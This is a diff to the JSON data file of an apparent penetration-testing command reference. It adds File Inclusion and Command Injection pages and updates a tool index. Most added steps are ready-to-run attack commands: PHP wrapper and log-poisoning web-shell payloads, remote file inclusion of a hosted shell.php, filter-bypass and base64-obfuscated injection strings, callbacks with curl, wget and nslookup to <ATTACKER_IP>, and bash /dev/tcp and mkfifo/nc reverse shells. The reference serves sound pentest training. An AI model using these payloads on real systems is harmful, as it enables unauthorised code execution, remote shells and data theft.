+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>/<PATH>?file=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7ID8%2B&cmd=id\"\ncurl -sS -X POST --data '<?php system($_GET[\"cmd\"]); ?>' \"http://<TARGET_IP>/<PATH>?file=php://input&cmd=id\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=expect://id\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "`allow_url_include=On` for `data://` and `php://input`, or the `expect` extension for `expect://`. Confirm it in Step 03 before trying these.",
+        "lookFor": "`uid=` in the response, which proves command execution as the web user.",
+        "decision": "code runs → Step 07 for a stable shell. Wrappers disabled → Step 05.",
+        "next": "Step 05 or Step 07.",
+        "mistake": "sending `php://input` as a GET request with no body. The payload must be the POST body, and the content type must not be stripped.",
+        "evidence": "the wrapper, the payload, and the command output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "lfi",
+       "tags": [
+        "lfi"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "file-inclusion-05",
+       "n": "05",
+       "title": "Poison a log",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>/<PATH>?file=../../../../var/log/apache2/access.log\" | head\ncurl -sS \"http://<TARGET_IP>/<PATH>\" -A '<?php system($_GET[\"cmd\"]); ?>'\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=../../../../var/log/apache2/access.log&cmd=id\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=../../../../var/log/nginx/access.log&cmd=id\""
+        },
+        {
+         "lang": "bash",
+         "code": "curl -sS -b \"PHPSESSID=<COOKIE_VALUE>\" \"http://<TARGET_IP>/<PATH>?file=../../../../var/lib/php/sessions/sess_<COOKIE_VALUE>\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "the web user can read a log file that records your input. This writes attacker-controlled text into a system file; use a lab target only.",
+        "lookFor": "your User-Agent string in the log, then `uid=` when the same log is included with `cmd=id`.",
+        "decision": "execution works → Step 07. The log is unreadable → try the session file, `/proc/self/environ`, or an SSH auth log.",
+        "next": "Step 07.",
+        "mistake": "poisoning a log that rotates or is compressed. Confirm the exact path and that your line is still there before including it.",
+        "evidence": "the log path, the poisoned line, and the command output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "lfi",
+       "tags": [
+        "lfi"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "file-inclusion-06",
+       "n": "06",
+       "title": "Test remote file inclusion",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "echo '<?php system($_GET[\"cmd\"]); ?>' > shell.php\npython3 -m http.server 80\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=http://<ATTACKER_IP>/shell.php&cmd=id\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=\\\\\\\\<ATTACKER_IP>\\\\share\\\\shell.php&cmd=id\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a request from the target in your HTTP log, then `uid=` in the response.",
+        "decision": "the target fetches your file and executes it → you have RCE. The target fetches but does not execute → it is including data, not PHP; use Step 04 or Step 05.",
+        "next": "Step 07.",
+        "mistake": "hosting the payload on a port the target cannot reach. Use 80/443 and confirm the target's egress first.",
+        "evidence": "the access log from your server and the command output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "lfi",
+       "tags": [
+        "lfi"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "file-inclusion-07",
+       "n": "07",
+       "title": "Turn LFI into a shell",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>/<PATH>?file=php://input&cmd=id\" --data '<?php system(\"bash -c \\\"bash -i >& /dev/tcp/<ATTACKER_IP>/<LOCAL_PORT> 0>&1\\\"\"); ?>'\nnc -lvnp <LOCAL_PORT>"
+        },
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>/<PATH>?file=../../../../var/log/apache2/access.log&cmd=id\"\ncurl -sS \"http://<TARGET_IP>/<PATH>?file=../../../../var/log/apache2/access.log&cmd=uname%20-a\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "code execution from Step 04, 05, or 06. Use a harmless command first and keep the session short.",
+        "lookFor": "a reverse connection on your listener, or command output inside the HTTP response.",
+        "decision": "a shell arrives → local enumeration. Only output returns → stay with the web-shell loop and enumerate files, configs, and cron jobs.",
+        "next": "Linux privilege escalation.",
+        "mistake": "using an interactive `bash -i` payload through a wrapper that waits for EOF. Test with `id` first, then use a non-interactive reverse shell if it hangs.",
+        "evidence": "the payload, the listener output, and the `id` of the shell."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "lfi",
+       "tags": [
+        "lfi"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "file-inclusion-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "`/etc/passwd` reads",
+         "Read source (Step 03)",
+         "Stop at one file"
+        ],
+        [
+         "Traversal filtered",
+         "Try encoding or `....//` (Step 02)",
+         "Assume LFI is impossible"
+        ],
+        [
+         "Source readable",
+         "Look for credentials and sinks",
+         "Paste the whole file into the report"
+        ],
+        [
+         "`allow_url_include=On`",
+         "Wrapper RCE (Step 04)",
+         "Skip straight to a reverse shell"
+        ],
+        [
+         "Wrappers disabled",
+         "Log poisoning (Step 05)",
+         "Keep retrying `data://`"
+        ],
+        [
+         "RFI works",
+         "Host a shell (Step 06)",
+         "Host on an unreachable port"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "file-inclusion-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "Page shows the template, not the file",
+         "Parameter is not included",
+         "Confirm the parameter name"
+        ],
+        [
+         "`include(): failed to open stream`",
+         "Wrong path or disabled wrappers",
+         "Check the depth and `allow_url_include`"
+        ],
+        [
+         "Base64 output is garbage",
+         "Wrong filter chain",
+         "Use `convert.base64-encode` exactly"
+        ],
+        [
+         "`data://` does nothing",
+         "Wrapper disabled",
+         "Use log poisoning or an upload"
+        ],
+        [
+         "Log include shows no `uid=`",
+         "Log not executed or wrong path",
+         "Confirm the log is read as PHP"
+        ],
+        [
+         "Shell connects then dies",
+         "Payload needs a TTY",
+         "Use a non-interactive shell"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "file-inclusion-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The vulnerable parameter and the traversal string that worked.",
+        "Each file read, with the path and the sensitive lines.",
+        "The wrapper or log used for execution, and the command output.",
+        "The shell and its user context.",
+        "Cleanup of any uploaded file or poisoned artefact you created."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "file-inclusion-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`man php`, `man curl`.",
+        "PHP wrappers:",
+        "PortSwigger file inclusion:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "file-inclusion-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `php` and `curl`. No target was contacted, so every step is **Documented**. Wrapper availability, log paths, and permissions are environment dependent; Steps 04–07 are **Advanced** or **Conditional** and change or abuse the target."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 7,
+   "commandCount": 9
+  },
+  {
+   "slug": "command-injection",
+   "title": "Command Injection — Complete Command Reference",
+   "navTitle": "",
+   "icon": "⌨️",
+   "sector": "web",
+   "group": "web",
+   "groupLabel": "Web Attacks",
+   "kind": "web",
+   "order": 50,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "cmdi"
+   ],
+   "description": "command injection is where user input reaches a shell. The application usually builds a string like `ping -c 1 `, so a metacharacter ends the first command and starts yours. The hard part is not the first `id`; it is proving execution when output is hidden and getting past the filter that strips the obvious characters. Test one operator at a time and keep a baseline.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "command-injection-detect-command-injection",
+     "title": "Detect command injection",
+     "rawTitle": "Detect command injection",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "command-injection-01",
+       "n": "01",
+       "title": "Probe with a time delay",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -w '%{time_total}\\n' -o /dev/null -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1;sleep 5\"\ncurl -sS -w '%{time_total}\\n' -o /dev/null -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1|sleep 5\"\ncurl -sS -w '%{time_total}\\n' -o /dev/null -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1%26sleep%205\"\ncurl -sS -w '%{time_total}\\n' -o /dev/null -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1%60sleep%205%60\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "about five seconds of extra latency over the control request, repeatable.",
+        "decision": "a delay appears → Step 02 to find the working operator. No delay → try a callback in Step 05 or inspect the source for the shell call.",
+        "next": "Step 02.",
+        "mistake": "measuring a single request. Run the control and the payload twice each; a slow proxy can fake a result.",
+        "evidence": "the timings for the control and each operator."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "cmdi",
+       "tags": [
+        "cmdi"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "command-injection-02",
+       "n": "02",
+       "title": "Find the working operator",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1;id\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1%3Bid\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1%7Cid\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1%26%26id\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1%24(id)\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1%0aid\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`uid=` and `gid=` in the response, or a change in the output that only your command could produce.",
+        "decision": "output returns → Step 03 for a real shell. The request runs but no output → blind injection; Step 05.",
+        "next": "Step 03 or Step 05.",
+        "mistake": "sending an unencoded `&` in a form body. It separates POST parameters, so the server never sees it as part of the value.",
+        "evidence": "the operator, the encoded request, and the output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "cmdi",
+       "tags": [
+        "cmdi"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "command-injection-exploit",
+     "title": "Exploit",
+     "rawTitle": "Exploit",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "command-injection-03",
+       "n": "03",
+       "title": "Bypass space and character filters",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1;cat${IFS}/etc/passwd\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1;cat%09/etc/passwd\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1;{cat,/etc/passwd}\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1;cat</etc/passwd\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1;c\\at /etc/passwd\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "file contents despite a filter that removes plain spaces.",
+        "decision": "a bypass works → Step 04 to reach a shell. Every variant is stripped → identify which character is blocked by testing one at a time.",
+        "next": "Step 04.",
+        "mistake": "assuming `${IFS}` is expanded when the value is single-quoted in the application. Test tab (`%09`), `$IFS`, and brace expansion separately.",
+        "evidence": "the blocked character, the bypass, and the resulting output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "cmdi",
+       "tags": [
+        "cmdi"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "command-injection-04",
+       "n": "04",
+       "title": "Obfuscate blocked commands",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1;wh\\oami\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1;who\\$@ami\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1;echo d2hvYW1p|base64 -d|sh\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1;/???/??/???ami\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1;a=who;b=ami;\\$a\\$b\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the blocked command still executes — `www-data`, `uid=`, or file contents.",
+        "decision": "a variant works → Step 06. Nothing works → the filter may block the operator itself; go back to Step 02 with the remaining operators.",
+        "next": "Step 06.",
+        "mistake": "using quote-splitting inside a context that is already quoted. `who\"a\"mi` fails if the whole value is single-quoted; check how the application wraps it.",
+        "evidence": "the exact obfuscation and the output it produced."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "cmdi",
+       "tags": [
+        "cmdi"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "command-injection-05",
+       "n": "05",
+       "title": "Exfiltrate when output is blind",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "python3 -m http.server 80\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1;curl http://<ATTACKER_IP>/probe\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1;wget -qO- http://<ATTACKER_IP>/probe\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1;nslookup <KEYWORD>.<ATTACKER_IP>\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1;ping -c 1 <ATTACKER_IP>\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "the target can reach your host over the chosen protocol. This sends data out of the target; use a lab target or an authorised scope.",
+        "lookFor": "a hit in the HTTP log or a DNS query, which proves the command ran even with no response body.",
+        "decision": "the callback arrives → Step 06. No callback → outbound traffic is filtered; fall back to time-based extraction.",
+        "next": "Step 06.",
+        "mistake": "using a hostname that does not resolve from the target. Use the IP and a port you have confirmed open.",
+        "evidence": "the listener log with the timestamp and the request line."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "cmdi",
+       "tags": [
+        "cmdi"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "command-injection-06",
+       "n": "06",
+       "title": "Get an interactive shell",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nc -lvnp <LOCAL_PORT>\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1;bash -c 'bash -i >& /dev/tcp/<ATTACKER_IP>/<LOCAL_PORT> 0>&1'\"\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -d \"ip=127.0.0.1;rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc <ATTACKER_IP> <LOCAL_PORT> >/tmp/f\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "confirmed command execution and a reachable port on your host. Use a harmless command first.",
+        "lookFor": "a connection on your listener and a prompt.",
+        "decision": "a shell arrives → stabilise it and enumerate. Only blind execution → keep using the callback channel and read files with `curl` exfiltration.",
+        "next": "Linux privilege escalation.",
+        "mistake": "",
+        "evidence": "the payload, the listener output, and `id`."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "cmdi",
+       "tags": [
+        "cmdi"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "command-injection-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "Delay only on the injected request",
+         "Find the operator (Step 02)",
+         "Trust one slow response"
+        ],
+        [
+         "`uid=` in the response",
+         "Get a shell (Step 06)",
+         "Stop at `id`"
+        ],
+        [
+         "Spaces stripped",
+         "`${IFS}`, tab, braces (Step 03)",
+         "Retry the same payload"
+        ],
+        [
+         "Command name blocked",
+         "Obfuscate it (Step 04)",
+         "Assume the filter is unbreakable"
+        ],
+        [
+         "Blind execution",
+         "Callback (Step 05)",
+         "Guess output"
+        ],
+        [
+         "Outbound blocked",
+         "Time-based extraction",
+         "Give up on execution"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "command-injection-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`&` breaks the request",
+         "It separates POST fields",
+         "URL-encode as `%26`"
+        ],
+        [
+         "Payload reflected, not run",
+         "Input is echoed, not executed",
+         "Test another parameter"
+        ],
+        [
+         "`sleep` never delays",
+         "Operator wrong or filtered",
+         "Try all six operators"
+        ],
+        [
+         "Command runs but no output",
+         "Blind injection",
+         "Use a callback or timing"
+        ],
+        [
+         "Shell connects then closes",
+         "Payload needs a TTY or quoting is wrong",
+         "Use a different reverse shell"
+        ],
+        [
+         "Filter removes `${IFS}`",
+         "Brace expansion is filtered too",
+         "Use tab encoding"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "command-injection-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The vulnerable parameter, the operator, and the exact request.",
+        "The filter behaviour you discovered and the bypass that worked.",
+        "The command output or the callback proving execution.",
+        "The shell and its user context.",
+        "Any file written or service changed, and its cleanup."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "command-injection-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`man bash`, `man curl`, `man nc`.",
+        "OWASP command injection:",
+        "PortSwigger OS command injection:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "command-injection-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `bash`, `curl` and `nc`. No target was contacted, so every step is **Documented**. Shell expansion and filter behaviour are environment dependent; Steps 05–06 are **Conditional** or **Advanced** and send traffic out of the target."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 6,
+   "commandCount": 6
+  },
+  {
    "id": "4011e51238b581e089f0d5627050ff81",
    "slug": "exploit-research",
    "title": "Exploit Research & Payload Handling — Complete Command Reference",
@@ -28677,7 +30271,7 @@
         [
          "Documented",
          "Standard technique from the source handbook; not executed and not checked against an installed tool.",
-         "267"
+         "293"
         ]
        ]
       },
@@ -29224,7 +30818,7 @@
          "Kali / Linux",
          "user",
          "No default timeout: add --max-time on anything that can hang. -I is HEAD and behaves differently from a GET.",
-         "Troubleshooting, Directory & Virtual Host Enumeration, FTP, WinRM, Debug Ports, POP3 & IMAP, Oracle TNS, HTTP & HTTPS, Shells & File Transfer, Tunneling & Pivoting"
+         "Troubleshooting, Directory & Virtual Host Enumeration, FTP, WinRM, Debug Ports, POP3 & IMAP, Oracle TNS, HTTP & HTTPS, SQL Injection, Cross-Site Scripting, File Inclusion, Command Injection, Shells & File Transfer, Tunneling & Pivoting"
         ],
         [
          "**feroxbuster**",
@@ -29290,6 +30884,15 @@
          "SMTP, POP3 & IMAP, HTTP & HTTPS, Linux Privilege Escalation"
         ],
         [
+         "**sqlmap**",
+         "`sqlmap`",
+         "sqlmap; `sudo apt install sqlmap`",
+         "Kali / Linux",
+         "user",
+         "Automates injection detection and dumping. Prefer manual proof first; --batch stops interactive prompts, and --os-shell changes target state.",
+         "SQL Injection"
+        ],
+        [
          "**sslscan**",
          "`sslscan`",
          "sslscan; `sudo apt install sslscan`",
@@ -29314,7 +30917,7 @@
          "Kali / Linux",
          "user",
          "-m mirrors recursively; anonymous FTP needs anonymous:anonymous@ in the URL.",
-         "FTP, Shells & File Transfer, Linux Privilege Escalation"
+         "FTP, Command Injection, Shells & File Transfer, Linux Privilege Escalation"
         ],
         [
          "**WhatWeb**",
@@ -29635,7 +31238,7 @@
          "Kali / Linux",
          "user; root to bind low ports",
          "OpenBSD netcat has no -e; use mkfifo or the bash /dev/tcp trick. -w sets a timeout.",
-         "Troubleshooting, FTP, SMTP, Debug Ports, POP3 & IMAP, Rsync, r-services, VNC & X11, Exploit Research & Payload Handling, Shells & File Transfer, Tunneling & Pivoting"
+         "Troubleshooting, FTP, SMTP, Debug Ports, POP3 & IMAP, Rsync, r-services, VNC & X11, File Inclusion, Command Injection, Exploit Research & Payload Handling, Shells & File Transfer, Tunneling & Pivoting"
         ],
         [
          "**netstat**",
@@ -29680,7 +31283,7 @@
          "Kali / Linux",
          "user",
          "python3 -m http.server is the transfer server; the pty module gives a stable shell.",
-         "SMTP, RDP, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Linux Privilege Escalation, Tunneling & Pivoting"
+         "SMTP, RDP, Cross-Site Scripting, File Inclusion, Command Injection, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Linux Privilege Escalation, Tunneling & Pivoting"
         ],
         [
          "**rlwrap**",
@@ -30236,6 +31839,22 @@
    "label": "X11"
   },
   {
+   "id": "sqli",
+   "label": "SQL Injection"
+  },
+  {
+   "id": "xss",
+   "label": "XSS"
+  },
+  {
+   "id": "lfi",
+   "label": "File Inclusion"
+  },
+  {
+   "id": "cmdi",
+   "label": "Command Injection"
+  },
+  {
    "id": "impacket",
    "label": "Impacket"
   },
@@ -30341,9 +31960,9 @@
    "icon": "🕸️",
    "order": 40,
    "description": "The web surface in the order you meet it: directories, logins, injection, file handling and the app that is already installed.",
-   "pageCount": 1,
-   "stepCount": 16,
-   "commandCount": 13
+   "pageCount": 5,
+   "stepCount": 42,
+   "commandCount": 46
   },
   {
    "id": "exploitation",
